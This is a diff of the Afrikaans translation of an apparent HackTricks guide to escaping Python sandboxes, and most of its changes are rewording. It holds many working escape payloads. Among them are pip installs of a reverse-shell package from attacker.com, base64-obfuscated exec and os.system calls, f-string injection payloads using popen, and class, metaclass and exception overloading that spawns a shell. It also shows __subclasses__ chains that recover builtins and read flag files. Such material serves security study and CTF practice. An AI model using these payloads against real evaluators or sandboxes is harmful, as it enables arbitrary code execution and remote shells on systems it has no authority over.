@@ -1,15 +1,15 @@
-# Omseil Python-sandboxes
+# <span class="translation-source-anchor" id="bypass-python-sandboxes"></span>Omseil Python-sandkaste
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-Hierdie is ’n paar truuks om Python-sandbox-beskerming te omseil en arbitrêre opdragte uit te voer.<sup>[[1]](#references)[[2]](#references)</sup>
+Hier is ’n paar truuks om Python-sandkasbeskerming te omseil en arbitrêre opdragte uit te voer.<sup>[[1]](#references)[[2]](#references)</sup>
 
 {{#ref}}
 js2py-sandbox-escape-cve-2024-28397.md
 {{#endref}}
 
 
-## Biblioteke vir opdraguitvoering
+## <span class="translation-source-anchor" id="command-execution-libraries"></span>Biblioteke vir opdraguitvoering
 
 Die eerste ding wat jy moet weet, is of jy kode direk met ’n reeds ingevoerde biblioteek kan uitvoer, of enige van hierdie biblioteke kan invoer:
 
@@ -46,21 +46,21 @@ execfile('/usr/lib/python2.7/os.py')
 system('ls')
 ```
 
-Onthou dat die _**open**_ en _**read**_-funksies nuttig kan wees om **lêers** binne die python-sandbox **te lees** en om **kode te skryf** wat jy kan **uitvoer** om die sandbox te **omseil**.
+Onthou dat die _**open**_ - en _**read**_ -funksies nuttig kan wees om **lêers te lees** binne die Python-sandkas en om **kode te skryf** wat jy kan **uitvoer** om die sandkas te **omseil** .
 
-> [!CAUTION] > Die **Python2 input()**-funksie laat toe dat python-kode uitgevoer word voordat die program ineenstort.
+> [!CAUTION] > Die **Python2 input()** -funksie laat jou toe om Python-kode uit te voer voordat die program ineenstort.
 
-Python probeer om **biblioteke eerste uit die huidige gids te laai** (die volgende opdrag sal wys waarvandaan python modules laai): `python3 -c 'import sys; print(sys.path)'`
+Python probeer **eers biblioteke uit die huidige gids laai** (die volgende opdrag wys waarvandaan Python modules laai): `python3 -c 'import sys; print(sys.path)'`
 
-![Bypass Python sandboxes - Command Execution Libraries: Python probeer om modules eerste uit die huidige gids te laai (die volgende opdrag sal wys waarvandaan python modules laai...](<../../../images/image (559).png>)
+![Omseil Python-sandkaste - Biblioteke vir opdraguitvoering: Python probeer eers biblioteke uit die huidige gids laai (die volgende opdrag wys waarvandaan Python modules laai...](<../../../images/image (559).png>)
 
-## Bypass pickle-sandbox met die standaard geïnstalleerde python-pakkette
+## <span class="translation-source-anchor" id="bypass-pickle-sandbox-with-the-default-installed-python-packages"></span>Omseil pickle-sandkas met die verstek geïnstalleerde Python-pakkette
 
-### Standaardpakkette
+### <span class="translation-source-anchor" id="default-packages"></span>Verstekpakkette
 
-Jy kan ’n **lys van vooraf geïnstalleerde** pakkette hier vind: [https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html](https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html)\
-Let daarop dat jy vanuit ’n pickle die python-omgewing kan laat **willekeurige biblioteke invoer** wat op die stelsel geïnstalleer is.\
-Byvoorbeeld, die volgende pickle sal, wanneer dit gelaai word, die pip-biblioteek invoer om dit te gebruik:
+Jy kan ’n **lys van vooraf geïnstalleerde** pakkette hier kry: [https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html](https://docs.qubole.com/en/latest/user-guide/package-management/pkgmgmt-preinstalled-packages.html)\
+Let daarop dat jy vanuit ’n pickle die Python-omgewing **arbitrêre biblioteke kan laat invoer** wat op die stelsel geïnstalleer is.\
+Die volgende pickle sal byvoorbeeld, wanneer dit gelaai word, die pip-biblioteek invoer om dit te gebruik:
 
 ```python
 #Note that here we are importing the pip library so the pickle is created correctly
@@ -77,44 +77,44 @@ print(base64.b64encode(pickle.dumps(P(), protocol=0)))
 
 Vir meer inligting oor hoe pickle werk, kyk hier: [https://checkoway.net/musings/pickle/](https://checkoway.net/musings/pickle/).<sup>[[16]](#references)</sup>
 
-### Pip-pakket
+### <span class="translation-source-anchor" id="pip-package"></span>Pip-pakket
 
-Truuk gedeel deur **@isHaacK**
+Wenk gedeel deur **@isHaacK**
 
-As jy toegang het tot `pip` of `pip.main()`, kan jy ’n arbitrêre pakket installeer en ’n reverse shell verkry deur die volgende aan te roep:
+As jy toegang tot `pip` of `pip.main()` het, kan jy ’n arbitrêre pakket installeer en ’n omgekeerde dop verkry deur die volgende aan te roep:
 
 ```bash
 pip install http://attacker.com/Rerverse.tar.gz
 pip.main(["install", "http://attacker.com/Rerverse.tar.gz"])
 ```
 
-Jy kan die pakket hier aflaai om die reverse shell te skep. Let asseblief daarop dat jy dit voor gebruik moet **dekomprimeer, die `setup.py` verander en jou IP vir die reverse shell invoer**:
+Jy kan die pakket om die omgekeerde dop te skep hier aflaai. Let asseblief daarop dat jy dit voor gebruik moet **dekomprimeer, die `setup.py` verander en jou IP-adres vir die omgekeerde dop invoer**:
 
 {{#file}}
 Reverse.tar (1).gz
 {{#endfile}}
 
 > [!TIP]
-> Hierdie pakket heet `Reverse`. Dit is egter spesiaal saamgestel sodat die res van die installasie sal misluk wanneer jy die reverse shell verlaat; daarom **sal geen ekstra Python-pakket op die bediener geïnstalleer agterbly wanneer jy vertrek nie**.
+> Hierdie pakket heet `Reverse`. Dit is egter spesiaal saamgestel sodat die res van die installasie misluk wanneer jy die omgekeerde dop verlaat, sodat **geen ekstra Python-pakket op die bediener geïnstalleer agterbly nie** wanneer jy vertrek.
 
-## Toets vir Python-uitdrukkingsevaluering
+## <span class="translation-source-anchor" id="python-expression-evaluation-probe"></span>Python-uitdrukkingsevalueringsondersoek
 
-Wanneer dit lyk asof invoer as ’n Python-uitdrukking geëvalueer word, kan ’n onskadelike oproep na `str()` help bevestig dat die resultaat uitgevoer word eerder as woordeliks teruggegee. Pas die omliggende aanhalingstekens by die inspuitingskonteks aan:<sup>[[19]](#references)</sup>
+Wanneer dit lyk asof ’n invoer as ’n Python-uitdrukking geëvalueer word, kan ’n onskadelike oproep na `str()` help bevestig dat die resultaat uitgevoer word eerder as onveranderd teruggestuur word. Pas die omliggende aanhalingstekens by die inspuitingskonteks aan:<sup>[[19]](#references)</sup>
 
 ```python
 "+str(True)+"  # If True is printed, the expression was evaluated.
 ```
 
-Moenie hierdie probe op sy eie as bewys beskou dat willekeurige stellings of bedryfstelselopdragte uitgevoer kan word nie; die sink kan dalk slegs ’n beperkte uitdrukkingsgrammatika blootstel.
+Moenie hierdie ondersoek alleen as bewys beskou dat arbitrêre stellings of bedryfstelselopdragte uitgevoer kan word nie; die invoerpunt kan slegs ’n beperkte uitdrukkingsdialek blootstel.
 
-Verwante web-toegangspunte: [server-side template injection](../../../pentesting-web/ssti-server-side-template-injection/README.md) en [deserialization](../../../pentesting-web/deserialization/README.md).
+Verwante webtoegangspunte: [bedienerkant-sjablooninspuiting](../../../pentesting-web/ssti-server-side-template-injection/README.md) en [deserialisering](../../../pentesting-web/deserialization/README.md).
 
-## Eval-ing van Python-kode
+## <span class="translation-source-anchor" id="eval-ing-python-code"></span>Eval van Python-kode
 
 > [!WARNING]
-> Let daarop dat exec meerreëlige stringe en ";" toelaat, maar eval nie (kyk na die walrus-operator)
+> Let daarop dat exec meerreëlige stringe en ";" toelaat, maar eval nie (kyk na die walsrus-operator).
 
-As sekere karakters verbied word, kan jy die **hex/octal/B64**-representasie gebruik om die beperking te **bypass**:
+As sekere karakters verbode is, kan jy die **heksadesimale/oktale/B64** -voorstelling gebruik om die beperking te **omseil** :
 
 ```python
 exec("print('RCE'); __import__('os').system('ls')") #Using ";"
@@ -137,9 +137,9 @@ exec('X19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2xzJyk='.decode("base64")) #Only python2
 exec(__import__('base64').b64decode('X19pbXBvcnRfXygnb3MnKS5zeXN0ZW0oJ2xzJyk='))
 ```
 
-### F-string-herwaarderingsbronne
+### <span class="translation-source-anchor" id="f-string-re-evaluation-sinks"></span>F-string-herwaarderingspunte
 
-’n Ander, baie algemene fout is om **aanvallerbeheerde data in ’n string in te voeg en daardie string dan as ’n f-string te evalueer**. Dit is **nie Jinja/SSTI nie**; die Python-interpreter voer self enigiets uit wat tydens die tweede evalueringstap binne `{...}` geplaas word:<sup>[[10]](#references)</sup>
+’n Ander, maar baie algemene fout is om **aanvallerbeheerde data in ’n string in te voeg en daardie string dan as ’n f-string te evalueer**. Dit is **nie** Jinja/SSTI nie; die Python-tolk voer enigiets uit wat tydens die tweede evalueringstap binne `{...}` geplaas word:<sup>[[10]](#references)</sup>
 
 ```python
 def template(first, last, gender):
@@ -157,13 +157,13 @@ eval(f"f'''{s}'''")
 # '5'
 ```
 
-Dus, as krulhakies, aanhalingstekens, punte, onderstrepingstekens en hakies toegelaat word, gee ’n payload soos die volgende gewoonlik command execution:
+As krulhakies, aanhalingstekens, punte, onderstrepings en hakies dus toegelaat word, lei ’n loonvrag soos die volgende gewoonlik tot opdraguitvoering:
 
 ```python
 {__import__("os").popen("id").read()}
 ```
 
-As spasies of shell-metakarakters gefiltreer word, omsluit die opdrag in Base64 en dekodeer dit binne die uitdrukking:
+As spasies of dopmetakarakters gefiltreer word, plaas die opdrag in Base64 en dekodeer dit binne die uitdrukking:
 
 ```python
 {__import__("os").popen(__import__("base64").b64decode("aWQK").decode()).read()}
@@ -173,10 +173,10 @@ Nuttige soekpatrone:
 
 - `eval(f"f'''{user_input}'''")`
 - `eval(f'f"{user_input}"')`
-- Kode wat ’n template met gebruikersdata opbou en dan `eval`, `exec` of `compile` op die herboude string aanroep
-- XML/JSON-hanteerders wat karakters met regexes valideer, maar steeds `{}` en aanhalingstekens toelaat
+- Kode wat ’n sjabloon met gebruikersdata bou en dan `eval`, `exec` of `compile` op die herboude string aanroep
+- XML-/JSON-hanteerders wat karakters met regexe valideer, maar steeds `{}` en aanhalingstekens toelaat
 
-As die sink agter ’n Flask-endpoint is wat rou XML/bytes van `request.data` ontleed, onthou dat `curl -d` standaard `application/x-www-form-urlencoded` gebruik, wat kan veroorsaak dat `request.data` leeg is. Gebruik eerder ’n **nie-form**-inhoudstipe:
+As die sink agter ’n Flask-eindpunt is wat rou XML/grepe van `request.data` ontleed, onthou dat `curl -d` standaard `application/x-www-form-urlencoded` gebruik, wat `request.data` leeg kan laat. Gebruik eerder ’n **nie-vorm** -inhoudtipe:
 
 ```bash
 curl http://127.0.0.1:54321/addPatient \
@@ -185,7 +185,7 @@ curl http://127.0.0.1:54321/addPatient \
   -d '<patient><firstname>a</firstname><lastname>b</lastname><sender_app>app</sender_app><timestamp>1</timestamp><birth_date>01/01/2000</birth_date><gender>{2+3}</gender></patient>'
 ```
 
-### Ander biblioteke wat toelaat dat Python-kode geëvalueer word
+### <span class="translation-source-anchor" id="other-libraries-that-allow-to-eval-python-code"></span>Ander biblioteke wat Python-kode kan evalueer
 
 ```python
 #Pandas
@@ -201,15 +201,15 @@ df.query("@pd.read_pickle('http://0.0.0.0:6334/output.exploit')")
 df.query("@pd.annotations.__class__.__init__.__globals__['__builtins__']['eval']('print(1)')")
 ```
 
-Sien ook 'n werklike ontsnapping uit 'n sandboxed evaluator in PDF-opwekkers:
+Sien ook ’n werklike ontsnapping uit ’n sandbox-evalueerder in PDF-opwekkers:
 
-- ReportLab/xhtml2pdf-evaluering van drievoudige hakies [[[...]]] → RCE (CVE-2023-33733). Dit misbruik rl_safe_eval om via geëvalueerde attribute (byvoorbeeld font color) toegang tot function.__globals__ en os.system te kry, en gee 'n geldige waarde terug om die weergawe stabiel te hou.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
+- ReportLab/xhtml2pdf-drievoudige-hakie[[[...]]]-uitdrukkingsbeoordeling → RCE (CVE-2023-33733). Dit misbruik rl_safe_eval om toegang tot function.__globals__ en os.system te verkry via geëvalueerde eienskappe (byvoorbeeld lettertipekleur), en gee ’n geldige waarde terug om die weergawe stabiel te hou.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
 
 {{#ref}}
 reportlab-xhtml2pdf-triple-brackets-expression-evaluation-rce-cve-2023-33733.md
 {{#endref}}
 
-## Operateurs en kort truuks
+## <span class="translation-source-anchor" id="operators-and-short-tricks"></span>Operateurs en kort truuks
 
 ```python
 # walrus operator allows generating variable inside a list
@@ -220,13 +220,13 @@ reportlab-xhtml2pdf-triple-brackets-expression-evaluation-rce-cve-2023-33733.md
 ## This is very useful for code injected inside "eval" as it doesn't support multiple lines or ";"
 ```
 
-## Strukturele pattern matching as ’n implisiete attribuutlees
+## <span class="translation-source-anchor" id="structural-pattern-matching-as-an-implicit-attribute-read"></span>Strukturele patroonpassing as ’n implisiete attribuutlesing
 
-In Python 3.10+ kontroleer ’n klaspatroon eers `isinstance(subject, Class)`. Vir ’n posisionele patroon koppel Python posisies via `Class.__match_args__` en lees daardie attribute intern vanaf die subject.<sup>[[18]](#references)</sup>
+In Python 3.10+ kontroleer ’n klaspatroon eers `isinstance(subject, Class)`. Vir ’n posisionele patroon karteer Python posisies via `Class.__match_args__` en lees intern daardie attribute vanaf die onderwerp.<sup>[[18]](#references)</sup>
 
-’n AST-filter wat net `ast.Attribute`-lesings of `getattr()`-aanroepe verwerp, kan hierdie `ast.MatchClass`-roete miskyk. Dit vereis dat `match/case` toegelaat word en dat ’n passende klas gebruik word waarvan `__match_args__` verander kan word; dit is nie ’n bypass wanneer die geïnspekteerde objek deur ’n proxy omhul word wat dieselfde beperking afdwing nie.<sup>[[17]](#references)</sup>
+’n AST-filter wat slegs `ast.Attribute`-lesings of `getattr()`-aanroepe verwerp, kan hierdie `ast.MatchClass`-roete miskyk. Dit vereis dat `match/case` toegelaat word en dat daar ’n passende klas is waarvan `__match_args__` verander kan word; dit is nie ’n omseiling wanneer die ondersoekte objek deur ’n instaanobjek omhul word wat dieselfde beperking afdwing nie.<sup>[[17]](#references)</sup>
 
-Byvoorbeeld, `namedtuple()` kan ’n veranderbare klas verskaf, selfs wanneer die blootgestelde builtins nie `__build_class__` bevat nie. As letterlike dunder-stringe gefilter word, bou die naam tydens looptyd. Die patroon hieronder haal `__reduce_ex__` op sonder om dit deur ingediende attribuutsintaksis te lees; in die gerapporteerde sandbox het protokol 4 die werklike Python-funksie `copyreg.__newobj__` as die eerste element van die rekonstruksieresep opgelewer.<sup>[[17]](#references)</sup>
+Byvoorbeeld, `namedtuple()` kan ’n veranderbare klas verskaf, selfs wanneer die blootgestelde ingeboude funksies nie `__build_class__` bevat nie. As letterlike dunder-stringe gefiltreer word, bou die naam tydens looptyd. Die patroon hieronder haal `__reduce_ex__` op sonder om dit via ingediende attribuutsintaksis te lees; in die gerapporteerde sandbox het protokol 4 die regte Python-funksie `copyreg.__newobj__` as die eerste element van die rekonstruksieresep opgelewer.<sup>[[17]](#references)</sup>
 
 ```python
 from collections import namedtuple
@@ -242,7 +242,7 @@ match Record(1):
 print(function)  # <function __newobj__ ...>
 ```
 
-’n Tweede klaspatroon moet met daardie werklike funksie ooreenstem voordat dit `__globals__` kan lees. Die gerapporteerde `_safe_type()`-vervanging het ’n **veranderbare funksietipe-proxy** vir `type(lambda: None)` teruggestuur wat nietemin sy funksie-instansietoets geslaag het. Slegs met daardie onveilige proxygedrag kan die volgende voortsetting die oorspronklike `__builtins__`-woordeboek en sy `__import__`-inskrywing blootlê; die werklike onveranderlike funksietipe kan nie op hierdie manier gewysig word nie. Sien [builtins recovery](#builtins) vir daaropvolgende primitiewe vir invoer en beveluitvoering.<sup>[[17]](#references)</sup>
+’n Tweede klaspatroon moet met daardie regte funksie ooreenstem voordat dit `__globals__` kan lees. Die gerapporteerde `_safe_type()`-vervanging het ’n **veranderbare instaanobjek vir ’n funksietipe** vir `type(lambda: None)` teruggegee wat nietemin die toets vir ’n funksie-instansie geslaag het. Slegs met dié onveilige gedrag van die instaanobjek kan die volgende voortsetting die oorspronklike `__builtins__`-woordeboek en sy `__import__`-inskrywing blootlê; die werklike onveranderlike funksietipe kan nie op hierdie manier gewysig word nie. Sien [herwinning van ingeboude funksies](#builtins) vir daaropvolgende invoer- en opdraguitvoeringsprimitiewe.<sup>[[17]](#references)</sup>
 
 ```python
 FunctionProxy = type(lambda: None)  # vulnerable sandbox's replacement type()
@@ -253,9 +253,9 @@ match function:
         importer = real_builtins[dunder("import")]
 ```
 
-## Beskermings omseil deur enkoderings (UTF-7)
+## <span class="translation-source-anchor" id="bypassing-protections-through-encodings-utf-7"></span>Omseiling van beskerming deur middel van enkoderings (UTF-7)
 
-In [**hierdie skrywe**](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy) word UFT-7 gebruik om arbitrêre Python-kode binne ’n oënskynlike sandbox te laai en uit te voer:<sup>[[11]](#references)</sup>
+In [**hierdie uiteensetting**](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy) word UFT-7 gebruik om arbitrêre Python-kode binne ’n oënskynlike sandkas te laai en uit te voer:<sup>[[11]](#references)</sup>
 
 ```python
 assert b"+AAo-".decode("utf_7") == "\n"
@@ -268,13 +268,13 @@ def f(x):
 """.lstrip()
 ```
 
-Dit is ook moontlik om dit met ander enkoderings te omseil, bv. `raw_unicode_escape` en `unicode_escape`.
+Dit is ook moontlik om dit te omseil deur ander enkoderings te gebruik, bv. `raw_unicode_escape` en `unicode_escape`.
 
-## Python-uitvoering sonder oproepe
+## <span class="translation-source-anchor" id="python-execution-without-calls"></span>Python-uitvoering sonder oproepe
 
-As jy in ’n Python-jail is wat **jou nie toelaat om oproepe te maak nie**, is daar steeds maniere om **willekeurige funksies, kode** en **opdragte** uit te voer.
+As jy in ’n Python-tronk is wat jou **nie toelaat om oproepe te maak nie**, is daar steeds maniere om **arbitrêre funksies en kode uit te voer** , asook **opdragte**.
 
-### RCE met [decorators](https://docs.python.org/3/glossary.html#term-decorator)
+### <span class="translation-source-anchor" id="rce-with-decorators"></span>RCE met [versierders](https://docs.python.org/3/glossary.html#term-decorator)
 
 ```python
 # From https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/
@@ -298,13 +298,13 @@ X = exec(X)
 class _:pass
 ```
 
-### RCE deur objekte te skep en te overload
+### <span class="translation-source-anchor" id="rce-creating-objects-and-overloading"></span>RCE deur voorwerpe te skep en oorlaaiing
 
-As jy ’n **klas kan verklaar** en ’n **objek** van daardie klas kan **skep**, kan jy **verskillende metodes skryf/oorheers** wat **geaktiveer** kan word **sonder** dat jy hulle **direk hoef aan te roep**.
+As jy ’n klas kan **verklaar** en ’n voorwerp van daardie klas kan **skep** , kan jy **verskillende metodes skryf/oorheers** wat **geaktiveer** kan word **sonder** dat jy hulle **direk hoef aan te roep**.
 
-#### RCE met pasgemaakte klasse
+#### <span class="translation-source-anchor" id="rce-with-custom-classes"></span>RCE met pasgemaakte klasse
 
-Jy kan sommige **klasmetodes** wysig (_deur bestaande klasmetodes te oorheers of ’n nuwe klas te skep_) sodat hulle **willekeurige kode uitvoer** wanneer hulle **geaktiveer word**, sonder dat jy hulle direk aanroep.
+Jy kan sommige **klasmetodes** wysig (_deur bestaande klasmetodes te oorheers of ’n nuwe klas te skep_) sodat hulle **arbitrêre kode uitvoer** wanneer hulle **geaktiveer** word, sonder dat jy hulle direk aanroep.
 
 ```python
 # This class has 3 different ways to trigger RCE without directly calling any function
@@ -356,9 +356,9 @@ __ior__ (k |= 'import os; os.system("sh")')
 __ixor__ (k ^= 'import os; os.system("sh")')
 ```
 
-#### Voorwerpe skep met [metaclasses](https://docs.python.org/3/reference/datamodel.html#metaclasses)
+#### <span class="translation-source-anchor" id="crating-objects-with-metaclasses"></span>Voorwerpe skep met [metaklasse](https://docs.python.org/3/reference/datamodel.html#metaclasses)
 
-Die belangrikste ding wat metaclasses ons toelaat om te doen, is **om ’n instansie van ’n klas te skep sonder om die konstruktor direk aan te roep**, deur ’n nuwe klas te skep met die teikenklas as ’n metaclass.<sup>[[15]](#references)</sup>
+Die belangrikste ding wat metaklasse ons toelaat om te doen, is om **’n instansie van ’n klas te maak sonder om die konstruktor** direk aan te roep, deur ’n nuwe klas te skep met die teik klas as metaklas.<sup>[[15]](#references)</sup>
 
 ```python
 # Code from https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/ and fixed
@@ -375,9 +375,9 @@ Sub['import os; os.system("sh")']
 ## You can also use the tricks from the previous section to get RCE with this object
 ```
 
-#### Skep van objekte met uitsonderings
+#### <span class="translation-source-anchor" id="creating-objects-with-exceptions"></span>Voorwerpe skep met uitsonderings
 
-Wanneer ’n **uitsondering geaktiveer word**, word ’n objek van **Exception** **geskep** sonder dat jy die konstruktor direk hoef aan te roep (’n truuk van [**@\_nag0mez**](https://mobile.twitter.com/_nag0mez)):
+Wanneer ’n **uitsondering geaktiveer word** , word ’n voorwerp van die **Exception** -tipe **geskep** sonder dat jy die konstruktor direk hoef aan te roep (’n truuk van [**@\_nag0mez**](https://mobile.twitter.com/_nag0mez)):
 
 ```python
 class RCE(Exception):
@@ -399,7 +399,7 @@ except Klecko as k:
 ## You can also use the tricks from the previous section to get RCE with this object
 ```
 
-### Meer RCE
+### <span class="translation-source-anchor" id="more-rce"></span>Meer RCE
 
 ```python
 # From https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/
@@ -423,7 +423,7 @@ __builtins__.__import__ = X
 {}[1337]
 ```
 
-### Lees lêer met builtins help & license
+### <span class="translation-source-anchor" id="read-file-with-builtins-help--license"></span>Lees lêers met ingeboude help en lisensie
 
 ```python
 __builtins__.__dict__["license"]._Printer__filenames=["flag"]
@@ -434,24 +434,24 @@ with (a as b):
     pass
 ```
 
-## Ingeboude funksies
+## <span class="translation-source-anchor" id="builtins"></span>Ingeboude funksies
 
-- [**Ingeboude funksies van python2**](https://docs.python.org/2/library/functions.html)
-- [**Ingeboude funksies van python3**](https://docs.python.org/3/library/functions.html)
+- [**Ingeboude funksies van Python 2**](https://docs.python.org/2/library/functions.html)
+- [**Ingeboude funksies van Python 3**](https://docs.python.org/3/library/functions.html)
 
-As jy toegang tot die **`__builtins__`**-objek kan kry, kan jy biblioteke invoer (let daarop dat jy ook hier ’n ander stringvoorstelling kan gebruik wat in die laaste afdeling gewys word):
+As jy toegang tot die **`__builtins__`** -objek het, kan jy biblioteke invoer (let daarop dat jy hier ook ’n ander stringvoorstelling kan gebruik wat in die laaste afdeling gewys is):
 
 ```python
 __builtins__.__import__("os").system("ls")
 __builtins__.__dict__['__import__']("os").system("ls")
 ```
 
-### Geen Builtins
+### <span class="translation-source-anchor" id="no-builtins"></span>Geen ingeboude funksies
 
-Wanneer jy nie `__builtins__` het nie, sal jy niks kan invoer of selfs lêers kan lees of skryf nie, aangesien **al die globale funksies** (soos `open`, `import`, `print`...) **nie gelaai is nie**.\
-Maar **python voer by verstek baie modules in die geheue in**. Hierdie modules lyk dalk onskadelik, maar sommige daarvan **voer ook gevaarlike** funksionaliteite in wat verkry kan word om selfs **arbitrary code execution** te bewerkstellig.<sup>[[4]](#references)[[5]](#references)</sup>
+Wanneer jy nie `__builtins__` het nie, sal jy niks kan invoer nie, en ook nie lêers kan lees of skryf nie, aangesien **al die globale funksies** (soos `open`, `import`, `print`...) **nie gelaai is nie**.\
+Python voer egter **by verstek baie modules in die geheue in**. Hierdie modules mag onskuldig lyk, maar sommige daarvan **voer ook gevaarlike funksionaliteit in** wat gebruik kan word om selfs **willekeurige kode uit te voer**.<sup>[[4]](#references)[[5]](#references)</sup>
 
-In die volgende voorbeelde kan jy sien hoe jy sommige van hierdie "**ongevaarlike**" modules wat gelaai is, kan **misbruik** om toegang te **verkry** tot **gevaarlike** **funksionaliteite** daarin.
+In die volgende voorbeelde kan jy sien hoe om sommige van hierdie "**onskuldige**" modules wat gelaai is, te **misbruik** om toegang te **verkry** tot **gevaarlike** **funksionaliteit** daarin.
 
 **Python2**
 
@@ -497,9 +497,9 @@ get_flag.__globals__['__builtins__']
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "builtins" in x.__init__.__globals__ ][0]["builtins"]
 ```
 
-[**Hieronder is ’n groter funksie**](#recursive-search-of-builtins-globals) om tientalle/**honderde** **plekke** te vind waar jy die **builtins** kan vind.
+[**Hieronder is ’n groter funksie**](#recursive-search-of-builtins-globals) om tientalle/**honderde** **plekke** te vind waar jy die **ingeboude funksies** kan vind.
 
-#### Python2 en Python3
+#### <span class="translation-source-anchor" id="python2-and-python3"></span>Python2 en Python3
 
 ```python
 # Recover __builtins__ and make everything easier
@@ -507,7 +507,7 @@ __builtins__= [x for x in (1).__class__.__base__.__subclasses__() if x.__name__ 
 __builtins__["__import__"]('os').system('ls')
 ```
 
-### Builtins payloads
+### <span class="translation-source-anchor" id="builtins-payloads"></span>Ingeboude funksie-vragte
 
 ```python
 # Possible payloads once you have found the builtins
@@ -517,9 +517,9 @@ __builtins__["__import__"]("os").system("ls")
 # See them below
 ```
 
-## Globals en locals
+## <span class="translation-source-anchor" id="globals-and-locals"></span>Globale en plaaslike veranderlikes
 
-Om die **`globals`** en **`locals`** na te gaan, is ’n goeie manier om te weet waartoe jy toegang het.
+Deur die **`globals`** en **`locals`** na te gaan, kan jy goed vasstel waartoe jy toegang het.
 
 ```python
 >>> globals()
@@ -545,15 +545,15 @@ class_obj.__init__.__globals__
 [<class '_frozen_importlib._ModuleLock'>, <class '_frozen_importlib._DummyModuleLock'>, <class '_frozen_importlib._ModuleLockManager'>, <class '_frozen_importlib.ModuleSpec'>, <class '_frozen_importlib_external.FileLoader'>, <class '_frozen_importlib_external._NamespacePath'>, <class '_frozen_importlib_external._NamespaceLoader'>, <class '_frozen_importlib_external.FileFinder'>, <class 'zipimport.zipimporter'>, <class 'zipimport._ZipImportResourceReader'>, <class 'codecs.IncrementalEncoder'>, <class 'codecs.IncrementalDecoder'>, <class 'codecs.StreamReaderWriter'>, <class 'codecs.StreamRecoder'>, <class 'os._wrap_close'>, <class '_sitebuiltins.Quitter'>, <class '_sitebuiltins._Printer'>, <class 'types.DynamicClassAttribute'>, <class 'types._GeneratorWrapper'>, <class 'warnings.WarningMessage'>, <class 'warnings.catch_warnings'>, <class 'reprlib.Repr'>, <class 'functools.partialmethod'>, <class 'functools.singledispatchmethod'>, <class 'functools.cached_property'>, <class 'contextlib._GeneratorContextManagerBase'>, <class 'contextlib._BaseExitStack'>, <class 'sre_parse.State'>, <class 'sre_parse.SubPattern'>, <class 'sre_parse.Tokenizer'>, <class 're.Scanner'>, <class 'rlcompleter.Completer'>, <class 'dis.Bytecode'>, <class 'string.Template'>, <class 'cmd.Cmd'>, <class 'tokenize.Untokenizer'>, <class 'inspect.BlockFinder'>, <class 'inspect.Parameter'>, <class 'inspect.BoundArguments'>, <class 'inspect.Signature'>, <class 'bdb.Bdb'>, <class 'bdb.Breakpoint'>, <class 'traceback.FrameSummary'>, <class 'traceback.TracebackException'>, <class '__future__._Feature'>, <class 'codeop.Compile'>, <class 'codeop.CommandCompiler'>, <class 'code.InteractiveInterpreter'>, <class 'pprint._safe_key'>, <class 'pprint.PrettyPrinter'>, <class '_weakrefset._IterationGuard'>, <class '_weakrefset.WeakSet'>, <class 'threading._RLock'>, <class 'threading.Condition'>, <class 'threading.Semaphore'>, <class 'threading.Event'>, <class 'threading.Barrier'>, <class 'threading.Thread'>, <class 'subprocess.CompletedProcess'>, <class 'subprocess.Popen'>]
 ```
 
-[**Hieronder is ’n groter funksie**](#recursive-search-of-builtins-globals) om tientalle/**honderde** **plekke** te vind waar jy die **globals** kan vind.
+[**Hieronder is ’n groter funksie**](#recursive-search-of-builtins-globals) om tientalle/**honderde** **plekke** te vind waar jy die **globale veranderlikes** kan vind.
 
-## Ontdek Arbitrêre Uitvoering
+## <span class="translation-source-anchor" id="discover-arbitrary-execution"></span>Ontdek willekeurige kode-uitvoering
 
-Hier wil ek verduidelik hoe jy maklik **meer gevaarlike gelaaide funksionaliteit kan ontdek** en meer betroubare exploits kan voorstel.
+Hier wil ek verduidelik hoe om maklik **meer gevaarlike gelaaide funksionaliteit te ontdek** en meer betroubare uitbuitings voor te stel.
 
-#### Toegang tot subclasses met omseilings
+#### <span class="translation-source-anchor" id="accessing-subclasses-with-bypasses"></span>Toegang tot subklasse met omseilings
 
-Een van die sensitiefste dele van hierdie tegniek is om **toegang tot die basisklasse se subclasses** te kry. In die vorige voorbeelde is dit gedoen met `''.__class__.__base__.__subclasses__()`, maar daar is **ander moontlike maniere**:
+Een van die mees kritieke dele van hierdie tegniek is om toegang tot **die basissubklasse** te kan kry. In die vorige voorbeelde is dit gedoen met `''.__class__.__base__.__subclasses__()`, maar daar is **ander moontlike maniere**:
 
 ```python
 #You can access the base from mostly anywhere (in regular conditions)
@@ -583,9 +583,9 @@ defined_func.__class__.__base__.__subclasses__()
 (''|attr('\x5f\x5fclass\x5f\x5f')|attr('\x5f\x5fmro\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')(1)|attr('\x5f\x5fsubclasses\x5f\x5f')()|attr('\x5f\x5fgetitem\x5f\x5f')(132)|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('popen'))('cat+flag.txt').read()
 ```
 
-### Vind gevaarlike biblioteke wat gelaai is
+### <span class="translation-source-anchor" id="finding-dangerous-libraries-loaded"></span>Vind gevaarlike gelaaide biblioteke
 
-Byvoorbeeld, as jy weet dat dit met die biblioteek **`sys`** moontlik is om **arbitrêre biblioteke in te voer**, kan jy soek na al die **modules wat gelaai is en `sys` binne-in hulle ingevoer het**:
+As jy byvoorbeeld weet dat jy met die biblioteek **`sys`** **willekeurige biblioteke kan invoer**, kan jy soek na al die **gelaaide modules wat sys daarin ingevoer het**:
 
 ```python
 [ x.__name__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "sys" in x.__init__.__globals__ ]
@@ -598,7 +598,7 @@ Daar is baie, en **ons het net een nodig** om opdragte uit te voer:
